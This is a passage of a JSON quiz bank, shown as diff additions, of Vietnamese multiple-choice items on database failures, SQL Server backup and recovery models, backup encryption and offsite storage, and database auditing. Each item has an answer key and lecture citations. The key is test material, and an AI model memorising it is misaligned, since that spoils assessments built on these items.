+    "explanation": "SL C7 tr.7 (GT tr.143): \"Các sự cố có thể xảy ra với hệ thống máy chủ CSDL và bản thân CSDL có thể được chia thành 3 loại: Sự cố với hệ quản trị CSDL (Instance failures); Sự cố ứng dụng hoặc giao dịch (Application/Transaction failures); Các sự cố phương tiện lưu trữ (Media failures)\""
+  },
+  {
+    "id": 578,
+    "chapter": "Chương 7",
+    "question": "Sự cố với hệ quản trị CSDL có tên tiếng Anh là:",
+    "options": [
+      "Instance failures",
+      "System failures",
+      "Media failures",
+      "Application failures"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.7 (GT tr.143): \"Sự cố với hệ quản trị CSDL (Instance failures)\""
+  },
+  {
+    "id": 579,
+    "chapter": "Chương 7",
+    "question": "Sự cố với hệ quản trị CSDL (Instance failures) có thể gây ra bởi ...",
+    "options": [
+      "lỗi phương tiện lưu trữ, lỗi hệ điều hành",
+      "lỗi bên trong hệ quản trị CSDL, lỗi hệ điều hành",
+      "lỗi xử lý dữ liệu, lỗi hệ điều hành",
+      "lỗi bên trong hệ quản trị CSDL, lỗi xử lý dữ liệu"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.8 (GT tr.143): \"Có thể gây ra bởi lỗi bên trong hệ quản trị CSDL, lỗi hệ điều hành\""
+  },
+  {
+    "id": 580,
+    "chapter": "Chương 7",
+    "question": "Sự cố ứng dụng hoặc giao dịch (Application/Transaction failures) xảy ra do ...",
+    "options": [
+      "các hỏng hóc đĩa cứng, RAID",
+      "các lỗi xử lý dữ liệu",
+      "các lỗi hệ điều hành",
+      "các lỗi bên trong hệ quản trị CSDL"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.9 (GT tr.143): \"Sự cố ứng dụng hoặc giao dịch (Application/Transaction failures): Do các lỗi xử lý dữ liệu\""
+  },
+  {
+    "id": 581,
+    "chapter": "Chương 7",
+    "question": "Các sự cố phương tiện lưu trữ (Media failures) gồm các hỏng hóc đối với các phương tiện lưu trữ như ... hoặc các phương tiện lưu trữ khác.",
+    "options": [
+      "RAM, RAID, băng từ",
+      "đĩa cứng, RAID, băng từ",
+      "đĩa cứng, RAID, bộ nhớ đệm",
+      "đĩa cứng, RAM, băng từ"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.10 (GT tr.143): \"Gồm các hỏng hóc đối với các phương tiện lưu trữ như đĩa cứng, RAID, băng từ hoặc các phương tiện lưu trữ khác\""
+  },
+  {
+    "id": 582,
+    "chapter": "Chương 7",
+    "question": "Các dạng sao lưu (SQL Server) gồm:",
+    "options": [
+      "Sao lưu toàn bộ, sao lưu log giao dịch, sao lưu các files",
+      "Sao lưu CSDL, sao lưu log kiểm toán, sao lưu các files",
+      "Sao lưu CSDL, sao lưu log giao dịch, sao lưu lược đồ",
+      "Sao lưu CSDL, sao lưu log giao dịch, sao lưu các files"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.11 (GT tr.143): \"Các dạng sao lưu (SQL Server): Sao lưu CSDL (Database backup); Sao lưu log giao dịch (Transaction log backup); Sao lưu các files (File backup).\""
+  },
+  {
+    "id": 583,
+    "chapter": "Chương 7",
+    "question": "Sao lưu toàn bộ (Full backup): Sao lưu toàn bộ dữ liệu tại thời điểm CSDL ...",
+    "options": [
+      "ở chế độ chỉ đọc",
+      "đã dừng hoạt động",
+      "vừa được khôi phục",
+      "đang hoạt động"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Sao lưu toàn bộ (Full backup): Sao lưu toàn bộ dữ liệu tại thời điểm CSDL đang hoạt động.\""
+  },
+  {
+    "id": 584,
+    "chapter": "Chương 7",
+    "question": "Dạng sao lưu nào thường được sử dụng ở lần sao lưu đầu tiên?",
+    "options": [
+      "Sao lưu phần thay đổi (Differential backup)",
+      "Sao lưu log giao dịch (Transaction log backup)",
+      "Sao lưu toàn bộ (Full backup)",
+      "Sao lưu một phần (Partial backup)"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Sao lưu toàn bộ (Full backup) ... Thường được sử dụng ở lần sao lưu đầu tiên.\""
+  },
+  {
+    "id": 585,
+    "chapter": "Chương 7",
+    "question": "Nhược điểm của sao lưu toàn bộ (Full backup) là:",
+    "options": [
+      "tốn nhiều thời gian và dung lượng đĩa",
+      "tốn nhiều thời gian và băng thông mạng",
+      "không hỗ trợ khôi phục theo thời điểm",
+      "thời gian khôi phục có thể dài hơn"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Nhược điểm: tốn nhiều thời gian và dung lượng đĩa.\""
+  },
+  {
+    "id": 586,
+    "chapter": "Chương 7",
+    "question": "Sao lưu phần thay đổi (Incremental/Differential backup): chỉ sao lưu phần thay đổi kể từ ...",
+    "options": [
+      "lần sao lưu toàn bộ đầu tiên",
+      "lần khôi phục gần nhất",
+      "lần khởi động CSDL gần nhất",
+      "lần sao lưu gần nhất"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Sao lưu phần thay đổi (Incremental/Differential backup): chỉ sao lưu phần thay đổi kể từ lần sao lưu gần nhất\""
+  },
+  {
+    "id": 587,
+    "chapter": "Chương 7",
+    "question": "Ưu điểm của sao lưu phần thay đổi (Incremental/Differential backup) là:",
+    "options": [
+      "Thời gian sao lưu ngắn và lượng chiếm đĩa cũng ít hơn",
+      "Thời gian khôi phục ngắn và lượng chiếm đĩa cũng ít hơn",
+      "Thời gian sao lưu ngắn và thời gian khôi phục ngắn hơn",
+      "Thời gian khôi phục ngắn và tải lên hệ thống ít hơn"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Ưu điểm: Thời gian sao lưu ngắn và lượng chiếm đĩa cũng ít hơn.\""
+  },
+  {
+    "id": 588,
+    "chapter": "Chương 7",
+    "question": "Nhược điểm của sao lưu phần thay đổi: Thời gian khôi phục có thể dài hơn do ...",
+    "options": [
+      "một dòng có thể được ghi log nhiều lần cho đến bản sao lưu toàn bộ",
+      "file log giao dịch có thể rất lớn cho đến bản cập nhật mới nhất",
+      "một dòng có thể được cập nhật nhiều lần cho đến bản cập nhật mới nhất",
+      "một bảng có thể được cập nhật nhiều lần cho đến bản sao lưu mới nhất"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.12 (GT tr.143): \"Nhược điểm: Thời gian khôi phục có thể dài hơn do một dòng có thể được cập nhật nhiều lần cho đến bản cập nhật mới nhất.\""
+  },
+  {
+    "id": 589,
+    "chapter": "Chương 7",
+    "question": "Trong MS-SQL, có thể tạo nhiệm vụ sao lưu CSDL (tự động, định kỳ) sử dụng ...",
+    "options": [
+      "Backup Plan",
+      "Restore Plan",
+      "Maintenance Plan",
+      "Recovery Plan"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.15: \"Tạo nhiệm vụ sao lưu CSDL trong MS-SQL sử dụng Maintenance Plan\" (GT tr.144: \"giao diện tạo một kế hoạch bảo trì cho tự động định kỳ sao lưu cơ sở dữ liệu\")"
+  },
+  {
+    "id": 590,
+    "chapter": "Chương 7",
+    "question": "Các mô hình khôi phục (Recovery) khi lựa chọn sao lưu gồm:",
+    "options": [
+      "Simple, Partial, Bulk_log",
+      "Simple, Full, Differential",
+      "Full, Partial, Differential",
+      "Simple, Full, Bulk_log"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.16 (GT tr.144): \"Các mô hình khôi phục (Recovery) khi lựa chọn sao lưu: Simple: Mô hình khôi phục đơn giản; Full: Mô hình khôi phục đầy đủ; Bulk_log: Mô hình khôi phục theo log khối.\""
+  },
+  {
+    "id": 591,
+    "chapter": "Chương 7",
+    "question": "Các mô hình khôi phục có ưu & nhược điểm riêng, nhưng trong thực tế, mô hình ... được sử dụng phổ biến.",
+    "options": [
+      "Simple và Full",
+      "Full và Differential",
+      "Simple và Bulk_log",
+      "Full và Bulk_log"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.16: \"Các mô hình khôi phục có ưu & nhược điểm riêng, nhưng trong thực tế, mô hình Simple và Full được sử dụng phổ biến.\""
+  },
+  {
+    "id": 592,
+    "chapter": "Chương 7",
+    "question": "Mô hình khôi phục Simple: Hỗ trợ khôi phục file, nhưng chỉ giới hạn với các file dữ liệu ... theo chế độ ...",
+    "options": [
+      "sơ cấp; chỉ đọc",
+      "thứ cấp; đọc - ghi",
+      "sơ cấp; đọc - ghi",
+      "thứ cấp; chỉ đọc"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.17 (GT tr.144): \"Hỗ trợ khôi phục file, nhưng chỉ giới hạn với các file dữ liệu thứ cấp theo chế độ chỉ đọc.\""
+  },
+  {
+    "id": 593,
+    "chapter": "Chương 7",
+    "question": "Đâu là một đặc điểm của mô hình khôi phục Simple?",
+    "options": [
+      "Tất cả các thao tác được logs đầy đủ",
+      "Không hỗ trợ sao lưu logs",
+      "Hỗ trợ khôi phục theo trang",
+      "Hỗ trợ khôi phục theo thời điểm"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.17 (GT tr.144): \"Simple: ... Một số thao tác có thể tạo log tối thiểu (ít log); Không hỗ hợ sao lưu logs; Không hỗ trợ khôi phục theo trang và theo thời điểm\""
+  },
+  {
+    "id": 594,
+    "chapter": "Chương 7",
+    "question": "Mô hình khôi phục Full: Hỗ trợ khôi phục tất cả các thao tác, bao gồm cả khôi phục theo ...",
+    "options": [
+      "thời điểm, theo giao dịch và khôi phục theo file",
+      "trang, theo bảng và khôi phục theo file",
+      "thời điểm, theo trang và khôi phục theo bảng",
+      "thời điểm, theo trang và khôi phục theo file"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.18 (GT tr.144): \"Hỗ trợ khôi phục tất cả các thao tác, bao gồm cả khôi phục theo thời điểm, theo trang và khôi phục theo file.\""
+  },
+  {
+    "id": 595,
+    "chapter": "Chương 7",
+    "question": "Bulk_log: Hoạt động tương tự như mô hình Full, trừ khi một số thao tác theo mẻ được ...",
+    "options": [
+      "log theo thời điểm",
+      "log theo khối",
+      "log tối thiểu",
+      "log đầy đủ"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.19 (GT tr.144): \"Hoạt động tương tự như mô hình Full, trừ khi một số thao tác theo mẻ được log tối thiểu\""
+  },
+  {
+    "id": 596,
+    "chapter": "Chương 7",
+    "question": "Bulk_log không hỗ trợ khôi phục theo ... khi các thao tác được log tối thiểu.",
+    "options": [
+      "giao dịch",
+      "trang",
+      "thời điểm",
+      "file"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.19 (GT tr.144): \"Tuy nhiên Bulk_log không hỗ trợ khôi phục theo thời điểm khi các thao tác được log tối thiểu.\""
+  },
+  {
+    "id": 597,
+    "chapter": "Chương 7",
+    "question": "Lệnh sao lưu CSDL trong MS-SQL có dạng:",
+    "options": [
+      "DUMP DATABASE test_db to DISK = 'D:\\backups\\test_db.bak'",
+      "BACKUP DATABASE test_db to DISK = 'D:\\backups\\test_db.bak'",
+      "BACKUP DB test_db to DISK = 'D:\\backups\\test_db.bak'",
+      "RESTORE DATABASE test_db to DISK = 'D:\\backups\\test_db.bak'"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.20 (GT tr.144-145): \"Ví dụ: BACKUP DATABASE test_db to DISK = 'D:\\backups\\test_db.bak'\""
+  },
+  {
+    "id": 598,
+    "chapter": "Chương 7",
+    "question": "Trong cú pháp lệnh BACKUP DATABASE của MS-SQL, tùy chọn nào trong mệnh đề WITH được dùng để sao lưu phần thay đổi?",
+    "options": [
+      "NORECOVERY",
+      "DIFFERENTIAL",
+      "INCREMENTAL",
+      "PARTIAL"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.20 (GT tr.144): \"BACKUP DATABASE { database_name | @database_name_var } TO <backup_device> [ WITH { DIFFERENTIAL | <general_WITH_options>\""
+  },
+  {
+    "id": 599,
+    "chapter": "Chương 7",
+    "question": "File log giao dịch (transaction log) lưu một dãy các ..., lưu trữ các bản ghi quá khứ, các thay đổi đã được thực hiện trên CSDL.",
+    "options": [
+      "bản ghi log",
+      "snapshot lược đồ",
+      "sự kiện kiểm toán",
+      "bản sao lưu"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.22 (GT tr.145): \"File log giao dịch (transaction log) lưu một dãy các bản ghi log, lưu trữ các bản ghi quá khứ, các thay đổi đã được thực hiện trên CSDL\""
+  },
+  {
+    "id": 600,
+    "chapter": "Chương 7",
+    "question": "Log giao dịch cũng cần được sao lưu định kỳ, kèm theo việc sao lưu CSDL. Đây là việc cần thiết để hỗ trợ khả năng ... và khống chế ...",
+    "options": [
+      "khôi phục theo thời điểm; số lượng giao dịch",
+      "khôi phục theo thời điểm; kích thước của file log",
+      "khôi phục theo trang; số lượng giao dịch",
+      "khôi phục theo trang; kích thước của file log"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.22 (GT tr.145): \"Đây là việc cần thiết để hỗ trợ khả năng khôi phục theo thời điểm và khống chế kích thước của file log\""
+  },
+  {
+    "id": 601,
+    "chapter": "Chương 7",
+    "question": "Các kiểu sao lưu file được hỗ trợ gồm:",
+    "options": [
+      "Full, Incremental, Differential",
+      "Full, Partial, Transactional",
+      "Full, Partial, Differential",
+      "Simple, Full, Bulk_log"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.23 (GT tr.146): \"Hỗ trợ các kiểu sao lưu file: Full: Sao lưu toàn bộ; Partial: Sao lưu một phần; Differential: Chỉ sao lưu thay đổi so với lần sao lưu trước đó.\""
+  },
+  {
+    "id": 602,
+    "chapter": "Chương 7",
+    "question": "Khôi phục dự phòng CSDL là một nhiệm vụ khó khăn đòi hỏi người thực hiện cần có ...",
+    "options": [
+      "kiến thức và kinh nghiệm về quản trị CSDL",
+      "kiến thức và kinh nghiệm về an toàn mạng",
+      "kiến thức và kinh nghiệm về lập trình CSDL",
+      "quyền quản trị cao nhất trên máy chủ CSDL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.24 (GT tr.147): \"Đây một nhiệm vụ khó khăn đòi hỏi người thực hiện cần có kiến thức và kinh nghiệm về quản trị CSDL\""
+  },
+  {
+    "id": 603,
+    "chapter": "Chương 7",
+    "question": "Khôi phục dự phòng CSDL có thể được thực hiện nhờ: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Sử dụng bản sao lưu CSDL",
+      "Sử dụng log giao dịch CSDL",
+      "Sử dụng snapshot lược đồ CSDL",
+      "Sử dụng log kiểm toán CSDL",
+      "Sử dụng file sao lưu CSDL"
+    ],
+    "answer": [
+      0,
+      1,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C7 tr.24 (GT tr.147): \"Khôi phục dự phòng CSDL có thể được thực hiện nhờ: Sử dụng bản sao lưu CSDL; Sử dụng file sao lưu CSDL; Sử dụng log giao dịch CSDL.\""
+  },
+  {
+    "id": 604,
+    "chapter": "Chương 7",
+    "question": "Khôi phục một phần (Partial recovery) là:",
+    "options": [
+      "Khôi phục một số bảng trong CSDL",
+      "Khôi phục chi tiết theo từng giao dịch",
+      "Khôi phục đến một thời điểm nào đó",
+      "Khôi phục một nhóm các file dữ liệu cụ thể"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.25 (GT tr.147): \"Khôi phục một phần (Partial recovery): Khôi phục đến một thời điểm nào đó.\""
+  },
+  {
+    "id": 605,
+    "chapter": "Chương 7",
+    "question": "Kiểu khôi phục nào đòi hỏi công cụ bổ sung của bên thứ 3?",
+    "options": [
+      "Khôi phục một phần (Partial recovery)",
+      "Khôi phục toàn bộ (Full recovery)",
+      "Khôi phục theo log khối (Bulk_log recovery)",
+      "Khôi phục theo giao dịch (Transactional recovery)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.25 (GT tr.147): \"Khôi phục theo giao dịch (Transactional recovery): đòi hỏi công cụ bổ sung của bên thứ 3.\""
+  },
+  {
+    "id": 606,
+    "chapter": "Chương 7",
+    "question": "Kiểm tra sau khôi phục: Kiểm tra dữ liệu để đảm bảo dữ liệu được khôi phục ...",
+    "options": [
+      "toàn vẹn, sẵn dùng",
+      "đầy đủ, chính xác",
+      "an toàn, bí mật",
+      "nhanh chóng, đầy đủ"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.25 (GT tr.148): \"Kiểm tra sau khôi phục: Kiểm tra dữ liệu để đảm bảo dữ liệu được khôi phục đầy đủ, chính xác.\""
+  },
+  {
+    "id": 607,
+    "chapter": "Chương 7",
+    "question": "Trong cú pháp lệnh RESTORE DATABASE của MS-SQL, các tùy chọn trạng thái trong mệnh đề WITH gồm:",
+    "options": [
+      "RECOVERY | NORECOVERY | STANDBY",
+      "RECOVERY | NORECOVERY | DIFFERENTIAL",
+      "SIMPLE | FULL | BULK_LOG",
+      "RECOVERY | STANDBY | DIFFERENTIAL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.28 (GT tr.148): \"RESTORE DATABASE { database_name | @database_name_var } [ FROM <backup_device> [ ,...n ] ] [ WITH { [ RECOVERY | NORECOVERY | STANDBY = {standby_file_name | @standby_file_name_var } ] ...\""
+  },
+  {
+    "id": 608,
+    "chapter": "Chương 7",
+    "question": "Ghi đè/dọn dẹp file sao lưu nhằm hạn chế ...",
+    "options": [
+      "khôi phục ngẫu nhiên",
+      "kích thước file log",
+      "rò rỉ dữ liệu sao lưu",
+      "\"rác\" sao lưu"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.29 (GT tr.146): \"Ghi đè/dọn dẹp file sao lưu nhằm hạn chế \"rác\" sao lưu\""
+  },
+  {
+    "id": 609,
+    "chapter": "Chương 7",
+    "question": "Đặt mật khẩu cho file sao lưu để tránh ...",
+    "options": [
+      "\"rác\" sao lưu",
+      "ghi đè ngẫu nhiên",
+      "bị đánh cắp và lạm dụng",
+      "khôi phục ngẫu nhiên"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.29 (GT tr.146): \"Sử dụng mật khẩu để bảo vệ file sao lưu: Đặt mật khẩu cho phương tiện lưu trữ; Đặt mật khẩu cho file sao lưu để tránh khôi phục ngẫu nhiên.\""
+  },
+  {
+    "id": 610,
+    "chapter": "Chương 7",
+    "question": "Đâu là một công cụ mã hóa file sao lưu?",
+    "options": [
+      "PowerBroker Auditor",
+      "Enforcive",
+      "LiteSpeed for SQL Server",
+      "ApexSQL Audit"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.31 (GT tr.147): \"Một số công cụ mã hóa file sao lưu: LiteSpeed for SQL Server; Red Gate SQL HyperBac; Các giải pháp sao lưu của bên thứ 3\" (các phương án còn lại là công cụ kiểm toán CSDL, tr.71)"
+  },
+  {
+    "id": 611,
+    "chapter": "Chương 7",
+    "question": "Transparent Data Encryption là một công nghệ của Microsoft cho phép mã hóa dữ liệu theo ... khi ghi vào và giải mã khi đọc ra.",
+    "options": [
+      "cột",
+      "khối",
+      "dòng",
+      "file"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.31: \"Transparent Data Encryption là một công nghệ của Microsoft cho phép mã hóa dữ liệu theo khối khi ghi vào và giải mã khi đọc ra.\""
+  },
+  {
+    "id": 612,
+    "chapter": "Chương 7",
+    "question": "Offsite backup: Là dạng sao lưu CSDL và/hoặc các thông tin liên quan sang ...",
+    "options": [
+      "file log giao dịch",
+      "phân vùng đĩa khác trên máy chủ CSDL",
+      "thiết bị lưu trữ/hệ thống khác",
+      "cùng phương tiện lưu trữ với CSDL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.32 (GT tr.147): \"Offsite backup: Là dạng sao lưu CSDL và/hoặc các thông tin liên quan sang thiết bị lưu trữ/hệ thống khác\""
+  },
+  {
+    "id": 613,
+    "chapter": "Chương 7",
+    "question": "Offsite backup nhằm đảm bảo an toàn cho dữ liệu trong trường hợp có sự cố đối với ...",
+    "options": [
+      "ứng dụng hoặc giao dịch",
+      "hệ quản trị CSDL hoặc hệ điều hành",
+      "tòa nhà hoặc một khu vực/thành phố",
+      "đĩa cứng, RAID hoặc băng từ"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.32 (GT tr.147): \"Nhằm đảm bảo an toàn cho dữ liệu trong trường hợp có sự cố đối với tòa nhà hoặc một khu vực/thành phố.\""
+  },
+  {
+    "id": 614,
+    "chapter": "Chương 7",
+    "question": "Đâu KHÔNG phải là biện pháp đảm bảo an ninh cho các file sao lưu offsite được nêu trong bài giảng?",
+    "options": [
+      "Mã hóa file sao lưu",
+      "Sử dụng nhân viên có thể tin cậy trong trường hợp vận chuyển file sao lưu",
+      "Mã hóa đường truyền dữ liệu từ hệ thống nguồn đến hệ thống lưu trữ file sao lưu",
+      "Ghi đè lên file sao lưu cũ"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.32 (GT tr.147): \"cần đảm bảo an ninh cho các file sao lưu offsite do chúng có thể bị đánh cắp và lạm dụng: Mã hóa file sao lưu; Mã hóa đường truyền dữ liệu từ hệ thống nguồn đến hệ thống lưu trữ file sao lưu; Sử dụng nhân viên có thể tin cậy trong trường hợp vận chuyển file sao lưu ...\" (ghi đè thuộc mục hạn chế \"rác\" sao lưu, tr.29)"
+  },
+  {
+    "id": 615,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán CSDL (Database auditing): Là việc ... các hành vi của người dùng thực hiện trên CSDL.",
+    "options": [
+      "phân quyền",
+      "xác thực",
+      "giám sát",
+      "ngăn chặn"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.37 (GT tr.148): \"Kiểm toán CSDL (Database auditing): Là việc giám sát các hành vi của người dùng thực hiện trên CSDL\""
+  },
+  {
+    "id": 616,
+    "chapter": "Chương 7",
+    "question": "Người quản trị CSDL thường cài đặt tính năng kiểm toán CSDL vì mục đích ..., nhằm đảm bảo những người không có thẩm quyền không được phép truy nhập vào dữ liệu.",
+    "options": [
+      "an ninh",
+      "hiệu năng",
+      "sao lưu",
+      "tuân thủ"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.37 (GT tr.148): \"Người quản trị CSDL thường cài đặt tính năng kiểm toán CSDL vì mục đích an ninh, nhằm đảm bảo những người không có thẩm quyền không được phép truy nhập vào dữ liệu.\""
+  },
+  {
+    "id": 617,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán CSDL: Việc giám sát cần được thực hiện ... trong suốt quá trình hoạt động của CSDL; việc xem xét các thông tin giám sát cần được thực hiện ... để sớm phát hiện các bất thường/sự cố trong hệ thống.",
+    "options": [
+      "thường xuyên; định kỳ",
+      "định kỳ; thường xuyên",
+      "thường xuyên; khi có sự cố",
+      "định kỳ; khi có sự cố"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.38 (GT tr.149): \"Việc giám sát cần được thực hiện thường xuyên trong suốt quá trình hoạt động của CSDL. Việc xem xét các thông tin giám sát cần được thực hiện định kỳ để sớm phát hiện các bất thường/sự cố trong hệ thống.\""
+  },
+  {
+    "id": 618,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán CSDL = Giám sát CSDL + ...",
+    "options": [
+      "Ghi logs các thao tác đăng nhập/đăng xuất CSDL",
+      "Xử lý và phân tích lỗi CSDL",
+      "Xem xét việc tuân thủ các chính sách quản trị và bảo mật CSDL",
+      "Sao lưu và khôi phục dự phòng CSDL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.39 (GT tr.148): \"Kiểm toán CSDL = Giám sát CSDL + Xem xét việc tuân thủ các chính sách quản trị và bảo mật CSDL\""
+  },
+  {
+    "id": 619,
+    "chapter": "Chương 7",
+    "question": "Hệ thống nào được giới thiệu trong bài giảng để giám sát tập trung?",
+    "options": [
+      "LiteSpeed",
+      "Maintenance Plan",
+      "HyperBac",
+      "Zabbix"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.40: \"Giám sát tập trung sử dụng hệ thống Zabbix\" (GT tr.149: \"một số hệ thống giám sát và kiểm toán cơ sở dữ liệu được sử dụng rộng rãi, như Zabbix ... và ApexSQL Audit\")"
+  },
+  {
+    "id": 620,
+    "chapter": "Chương 7",
+    "question": "Trong mô hình giám sát & kiểm toán các sự kiện diễn ra trong CSDL, thành phần thu thập sự kiện từ các Monitored Clients và Monitored Servers là:",
+    "options": [
+      "Audit DB",
+      "Audit Agent",
+      "Auditing System",
+      "Audit Collector"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.41 (hình): \"Mô hình giám sát & kiểm toán các sự kiện diễn ra trong CSDL\" — nhãn hình: Monitored Clients, Monitored Servers → Audit Collector → Audit DB."
+  },
+  {
+    "id": 621,
+    "chapter": "Chương 7",
+    "question": "Đâu KHÔNG phải là một dạng kiểm toán CSDL được nêu trong bài giảng?",
+    "options": [
+      "Kiểm toán việc thay đổi các dữ liệu nhạy cảm",
+      "Kiểm toán đăng nhập/đăng xuất CSDL",
+      "Kiểm toán sao lưu và khôi phục CSDL",
+      "Kiểm toán thay đổi mã nguồn của thủ tục, triger"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.42 (GT tr.149): \"Kiểm toán đăng nhập/đăng xuất CSDL; Kiểm toán nguồn sử dụng CSDL; Kiểm toán hoạt động DDL; Kiểm toán lỗi CSDL; Kiểm toán thay đổi mã nguồn của thủ tục, triger; Kiểm toán thay đổi đặc quyền và thông tin truy nhập; Kiểm toán việc thay đổi các dữ liệu nhạy cảm\""
+  },
+  {
+    "id": 622,
+    "chapter": "Chương 7",
+    "question": "Theo bài giảng, có bao nhiêu dạng kiểm toán CSDL?",
+    "options": [
+      "6",
+      "7",
+      "8",
+      "9"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.42 (GT tr.149): liệt kê 7 dạng: \"Kiểm toán đăng nhập/đăng xuất CSDL; Kiểm toán nguồn sử dụng CSDL; Kiểm toán hoạt động DDL; Kiểm toán lỗi CSDL; Kiểm toán thay đổi mã nguồn của thủ tục, triger; Kiểm toán thay đổi đặc quyền và thông tin truy nhập; Kiểm toán việc thay đổi các dữ liệu nhạy cảm\""
+  },
+  {
+    "id": 623,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán đăng nhập/đăng xuất CSDL: Các thông tin cần thu thập về 2 sự kiện đăng nhập, đăng xuất KHÔNG gồm:",
+    "options": [
+      "Username",
+      "Trạng thái (thành công, thất bại)",
+      "Tên ứng dụng client",
+      "Nội dung thay đổi"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.43 (GT tr.150): \"Các thông tin cần thu thập về 2 sự kiện trên bao gồm: Username; Địa chỉ IP của client; Tên ứng dụng client; Thời gian; Trạng thái (thành công, thất bại).\" (\"nội dung thay đổi\" thuộc kiểm toán thay đổi mã nguồn, tr.57)"
+  },
+  {
+    "id": 624,
+    "chapter": "Chương 7",
+    "question": "Trong ví dụ kiểm toán đăng nhập/đăng xuất trên MS-SQL, sự kiện đăng nhập và đăng xuất được ghi vào bảng nhờ được kích hoạt bởi ...",
+    "options": [
+      "triger",
+      "hàm",
+      "Maintenance Plan",
+      "thủ tục"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.47-48 (GT tr.151): \"Ghi sự kiện đăng nhập kích hoạt bởi triger\"; \"Ghi sự kiện đăng xuất kích hoạt bởi triger\""
+  },
+  {
+    "id": 625,
+    "chapter": "Chương 7",
+    "question": "Nguồn sử dụng CSDL gồm ...",
+    "options": [
+      "username và tên ứng dụng, hoặc thời gian kết nối đến CSDL",
+      "địa chỉ IP và tên ứng dụng, hoặc thời gian kết nối đến CSDL",
+      "địa chỉ IP và username, hoặc nút mạng kết nối đến CSDL",
+      "địa chỉ IP và tên ứng dụng, hoặc nút mạng kết nối đến CSDL"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.50 (GT tr.152): \"Nguồn sử dụng CSDL gồm địa chỉ IP và tên ứng dụng, hoặc nút mạng kết nối đến CSDL.\""
+  },
+  {
+    "id": 626,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán hoạt động DDL là kiểm toán việc thay đổi ...",
+    "options": [
+      "dữ liệu nhạy cảm trong các bảng của CSDL",
+      "lược đồ (schema), hoặc cấu trúc các bảng trong CSDL",
+      "mã nguồn của các thủ tục, hàm và các triger",
+      "đặc quyền và thông tin truy nhập"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.52 (GT tr.152): \"Kiểm toán hoạt động DDL (Data description language): Là kiểm toán việc thay đổi lược đồ (schema), hoặc cấu trúc các bảng trong CSDL\""
+  },
+  {
+    "id": 627,
+    "chapter": "Chương 7",
